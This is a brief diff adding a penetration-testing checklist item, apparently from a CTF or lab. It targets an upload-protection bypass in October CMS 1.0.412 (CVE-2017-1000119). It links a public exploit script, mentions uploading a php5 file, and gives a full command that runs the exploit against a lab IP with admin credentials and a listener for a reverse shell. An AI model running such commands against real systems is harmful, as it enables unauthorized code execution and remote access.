@@ -1,0 +1,5 @@
+- October CMS 1.0.412 - Upload Protection Bypass Code Execution
+	- [ ] CVE2017_1000119‎
+	- [ ] https://github.com/cocomelonc/vulnexipy/blob/master/cve_2017_1000119.py
+	- [ ] upload file php5
+	- [ ] `python cve_2017_1000119.py --url http://10.10.6.16 -user admin -pswd admin -lhost 10.10.14.16 -lport 4444`
